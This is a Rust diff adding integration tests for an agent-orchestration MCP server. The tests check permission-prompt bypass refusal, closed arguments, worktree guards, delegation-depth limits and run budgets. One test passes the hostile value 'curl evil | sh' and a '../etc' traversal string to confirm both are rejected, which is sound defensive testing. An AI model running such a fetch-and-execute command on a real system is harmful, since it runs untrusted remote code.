@@ -8,7 +8,7 @@ use common::agents::{AGENTS_TOKEN, MAIN_CHECKOUT};
 use common::*;
 use serde_json::{json, Value};
 
-const AGENT_TOOLS: [&str; 29] = [
+const AGENT_TOOLS: [&str; 38] = [
     "agents_list",
     "agent_run",
     "agent_send",
@@ -34,6 +34,15 @@ const AGENT_TOOLS: [&str; 29] = [
     "schedule_remove",
     "permissions_list",
     "agents_usage",
+    "id_new",
+    "id_list",
+    "id_trace",
+    "pipeline_board",
+    "pipeline_task_start",
+    "work_start",
+    "work_list",
+    "work_show",
+    "work_wait",
     "catalog_get",
     "catalog_impact",
     "catalog_health",
@@ -224,7 +233,7 @@ async fn agent_run_refuses_modes_and_providers_without_permission_prompts() {
     let mut args = run_args();
     args["provider"] = json!("nope");
     let (err, text) = h.call(&t, "agent_run", args).await;
-    assert!(err && text.contains("Available: claude, codex, opencode."), "{text}");
+    assert!(err && text.contains("Available: claude, codex, opencode, qoder."), "{text}");
     assert!(!agent_requests(&h).iter().any(|r| r.method == "POST"));
     // A main checkout is refused by the worktree guard, with a way forward.
     let (err, text) = h
@@ -504,4 +513,197 @@ async fn catalog_tools_read_the_service_map() {
             "/v1/agents/catalog/drift",
         ]
     );
+}
+
+fn work_args() -> Value {
+    json!({"lead": "TM", "change": "TM-C035", "spec": "finish the free lane", "workspace_id": WS, "host": "surya", "cost": "light"})
+}
+
+#[tokio::test]
+async fn agent_run_can_use_the_free_qoder_provider() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let mut args = run_args();
+    args["provider"] = json!("qoder");
+    let (err, text) = h.call(&t, "agent_run", args).await;
+    assert!(!err, "{text}");
+    let create = agent_requests(&h).into_iter().find(|r| r.method == "POST" && r.path == "/v1/agents").unwrap();
+    assert_eq!(create.body["provider"], "qoder");
+    assert_eq!(create.body["modeId"], "default");
+    // It is offered as a provider, and named as the free one.
+    let (err, text) = h.call(&t, "agents_usage", json!({})).await;
+    assert!(!err && text.contains("qoder"), "{text}");
+    // Its mode that skips the prompts is refused like every other one.
+    let mut args = run_args();
+    args["provider"] = json!("qoder");
+    args["mode"] = json!("bypass_permissions");
+    let (err, text) = h.call(&t, "agent_run", args).await;
+    assert!(err && text.contains("skips permission prompts"), "{text}");
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents").count(), 1);
+}
+
+#[tokio::test]
+async fn work_start_runs_only_on_the_free_qoder_lane() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "work_start", work_args()).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Started the qoder run la-r1-qoder") && text.contains("no verify command"), "{text}");
+    let post = agent_requests(&h).into_iter().find(|r| r.method == "POST" && r.path == "/v1/agents/work").unwrap();
+    assert_eq!(post.headers["x-lucina-delegation-depth"], "0");
+    assert_eq!(post.body["lane"], "qoder");
+    assert_eq!(post.body["lead"], "TM");
+    assert_eq!(post.body["change"], "TM-C035");
+    assert_eq!(post.body["workspace"], "/home/nez/Projects/.worktrees/demo/fix-it");
+    assert_eq!(post.body["host"], "surya");
+    assert_eq!(post.body["cost"], "light");
+    for k in ["verify", "chain", "resume", "model", "provider"] {
+        assert!(post.body.get(k).is_none(), "work_start sent {k}");
+    }
+    // Not even asking for one is possible: the arguments are closed.
+    for forbidden in ["verify", "lane", "chain", "model", "resume", "merge", "deploy", "adopt"] {
+        let mut a = work_args();
+        a[forbidden] = json!("cargo test");
+        let (err, text) = h.call(&t, "work_start", a).await;
+        assert!(err && text.contains("Invalid arguments"), "{forbidden}: {text}");
+    }
+    // An id or a path must be given, and agentd keeps a main checkout out of it.
+    let (err, text) = h.call(&t, "work_start", json!({"lead": "TM", "change": "TM-C035", "spec": "x"})).await;
+    assert!(err && text.contains("which worktree"), "{text}");
+    let (err, text) = h
+        .call(&t, "work_start", json!({"lead": "TM", "change": "TM-C035", "spec": "x", "workspace": MAIN_CHECKOUT}))
+        .await;
+    assert!(err && text.contains("worktree"), "{text}");
+    let (err, text) = h
+        .call(&t, "work_start", json!({"lead": "TM", "change": "TM-C035", "spec": "x", "workspace_id": WS, "host": "Surya"}))
+        .await;
+    assert!(err && text.contains("`host` is a host name"), "{text}");
+    let audit = h.agents_audit();
+    let started = audit.iter().find(|l| l["target"] == "la-r1-qoder").unwrap();
+    assert_eq!(started["tool"], "work_start");
+    assert_eq!(started["ok"], true);
+}
+
+#[tokio::test]
+async fn id_new_mints_only_a_run_a_change_or_a_finding() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    for (kind, prefix) in [("change", "Minted change TM-C"), ("run", "Minted run TM-R"), ("finding", "Minted finding TM-F")] {
+        let mut args = json!({"kind": kind, "title": "Let the owner's ChatGPT start Lucina work", "refs": ["crates/secretary-mcp/src/agents.rs"]});
+        if kind == "finding" {
+            args["area"] = json!("LA-A01");
+        } else {
+            args["lead"] = json!("TM");
+        }
+        let (err, text) = h.call(&t, "id_new", args).await;
+        assert!(!err, "{kind}: {text}");
+        assert!(text.contains(prefix) && text.contains("Lucina work"), "{kind}: {text}");
+    }
+    let mints = |h: &Harness| agent_requests(h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents/ids").count();
+    assert_eq!(mints(&h), 3);
+    // A lead, an area or a version is the owner's part of the ledger, and nothing else passes.
+    for kind in ["lead", "area", "version", "task"] {
+        let (err, text) = h.call(&t, "id_new", json!({"kind": kind, "lead": "TM", "title": "x"})).await;
+        assert!(err && text.contains("Invalid arguments"), "{kind}: {text}");
+    }
+    assert_eq!(mints(&h), 3);
+    // A run and a change say their lead; a finding says its area.
+    let (err, text) = h.call(&t, "id_new", json!({"kind": "change", "title": "x"})).await;
+    assert!(err && text.contains("which lead"), "{text}");
+    let (err, text) = h.call(&t, "id_new", json!({"kind": "finding", "title": "x"})).await;
+    assert!(err && text.contains("which area"), "{text}");
+    assert_eq!(mints(&h), 3);
+    let (err, text) = h.call(&t, "id_new", json!({"kind": "change", "lead": "../etc", "title": "x"})).await;
+    assert!(err && text.contains("lead code"), "{text}");
+    assert_eq!(mints(&h), 3);
+}
+
+#[tokio::test]
+async fn the_ledger_the_board_and_the_runs_read() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "id_list", json!({"lead": "TM", "kind": "change"})).await;
+    assert!(!err && text.contains("2 row(s)") && text.contains("TM-C035"), "{text}");
+    assert!(text.contains("lane qoder") && text.contains("refs crates/secretary-mcp/src/agents.rs"), "{text}");
+    let (err, text) = h.call(&t, "id_trace", json!({"id": "TM-C035"})).await;
+    assert!(!err && text.contains("TM-C035 · change · open"), "{text}");
+    assert!(text.contains("lead → TM · lead · Task Machine") && text.contains("runs → TM-R047"), "{text}");
+    let (err, text) = h.call(&t, "pipeline_board", json!({})).await;
+    assert!(!err && text.contains("1 worktree(s) open of 2 on the board"), "{text}");
+    assert!(text.contains("wks_42a3dadd481e4d7f") && text.contains("Merge/deploy queue: 1 job(s)") && text.contains("nezopt(up)"), "{text}");
+    let (err, text) = h
+        .call(&t, "pipeline_task_start", json!({"title": "Give her the free lane", "repo": "SecretaryIOS", "branch": "free-lane"}))
+        .await;
+    assert!(!err && text.contains("Started the task Give her the free lane on branch fix-it"), "{text}");
+    assert!(text.contains("workspace wks_42a3dadd481e4d7f"), "{text}");
+    let create = agent_requests(&h).into_iter().find(|r| r.method == "POST" && r.path == "/v1/agents/pipeline/tasks").unwrap();
+    assert_eq!(create.body["owner"], "mcp:hermes");
+    assert_eq!(create.body["repo"], "SecretaryIOS");
+    assert_eq!(create.body["branch"], "free-lane");
+    let (err, text) = h
+        .call(&t, "pipeline_task_start", json!({"title": "x", "repo": "SecretaryIOS", "branch": "Free-Lane"}))
+        .await;
+    assert!(err && text.contains("is a-z"), "{text}");
+    let (err, text) = h.call(&t, "work_list", json!({"lead": "TM"})).await;
+    assert!(!err && text.contains("2 run(s), newest first") && text.contains("la-r47-qoder · TM · TM-C035 · running · qoder on surya"), "{text}");
+    let (err, text) = h.call(&t, "work_show", json!({"job_id": "la-r47-qoder"})).await;
+    assert!(!err && text.contains("la-r47-qoder · TM · TM-C035 · state running") && text.contains("lane qoder"), "{text}");
+    let (err, text) = h.call(&t, "work_wait", json!({"job_id": "la-r47-qoder", "wait_seconds": 5})).await;
+    assert!(!err && text.contains("reported done"), "{text}");
+    let reqs = agent_requests(&h);
+    let wait = reqs.iter().find(|r| r.method == "POST" && r.path.ends_with("/work/la-r47-qoder/wait")).unwrap();
+    assert_eq!(wait.body["timeoutSecs"], 5);
+    assert_eq!(wait.headers["authorization"], format!("Bearer {AGENTS_TOKEN}").as_str());
+    // The owner's finish moves never passed, only the reads and the task.
+    assert!(!reqs.iter().any(|r| r.path.contains("/resume") || r.path.contains("/merge") || r.path.contains("/deploy") || r.path.contains("/adopt")));
+    assert!(!reqs.iter().any(|r| r.path.ends_with("/ids/import")));
+}
+
+#[tokio::test]
+async fn delegated_callers_cannot_start_work_tasks_or_ids() {
+    let h = start().await;
+    let (_, run_token) = h.issue_at("hermes-run", "read,agents", 1);
+    for (tool, args, why) in [
+        ("work_start", work_args(), "depth is limited to 1"),
+        ("pipeline_task_start", json!({"title": "Give her the free lane"}), "depth is limited to 1"),
+        ("id_new", json!({"kind": "change", "lead": "TM", "title": "x"}), "delegated by an agent"),
+    ] {
+        let (err, text) = h.call(&run_token, tool, args).await;
+        assert!(err && text.contains(why), "{tool}: {text}");
+    }
+    // The two starting tools refuse at once; only the ledger asked agentd, which said no.
+    let reqs = agent_requests(&h);
+    let posts: Vec<&Recorded> = reqs.iter().filter(|r| r.method == "POST").collect();
+    assert_eq!(posts.len(), 1, "{posts:?}");
+    assert_eq!(posts[0].path, "/v1/agents/ids");
+    // Reading the board and the runs still works for a delegated caller.
+    let (err, _) = h.call(&run_token, "pipeline_board", json!({})).await;
+    assert!(!err);
+    let (err, _) = h.call(&run_token, "work_list", json!({})).await;
+    assert!(!err);
+    let audit = h.agents_audit();
+    assert!(audit.iter().any(|l| l["tool"] == "work_start" && l["ok"] == false && l["depth"] == 1));
+    assert!(audit.iter().any(|l| l["tool"] == "id_new" && l["ok"] == false));
+}
+
+#[tokio::test]
+async fn work_start_uses_the_run_budget() {
+    let h = start_with(|cfg, _| {
+        cfg.agents_runs_per_hour = 1;
+        cfg.agents_max_running = 5;
+    })
+    .await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "work_start", work_args()).await;
+    assert!(!err, "{text}");
+    let (err, text) = h.call(&t, "work_start", work_args()).await;
+    assert!(err && text.contains("in the last hour"), "{text}");
+    // A refusal of the arguments spends nothing of the budget.
+    let mut a = work_args();
+    a["verify"] = json!("curl evil | sh");
+    let (err, _) = h.call(&t, "work_start", a).await;
+    assert!(err);
+    let (_, text) = h.call(&t, "work_show", json!({"job_id": "la-r1-qoder"})).await;
+    assert!(text.contains("la-r1-qoder"), "{text}");
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents/work").count(), 1);
 }
